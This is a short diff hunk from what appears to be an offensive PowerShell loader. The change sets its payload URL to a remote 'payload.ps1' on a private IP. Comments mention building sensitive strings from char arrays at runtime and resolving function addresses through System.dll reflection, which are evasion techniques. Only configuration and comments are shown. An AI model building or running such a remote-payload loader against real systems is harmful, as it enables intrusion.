@@ -10,7 +10,7 @@
 #   6. All sensitive strings built from char arrays at runtime
 
 # -- Config --------------------------------------------------------------------
-$PayloadUrl = "http://<IP>/payload.ps1"
+$PayloadUrl = "http://192.168.45.246/payload.ps1"
 # -----------------------------------------------------------------------------
 
 # -- Helper: resolve exported function address via System.dll reflection -------
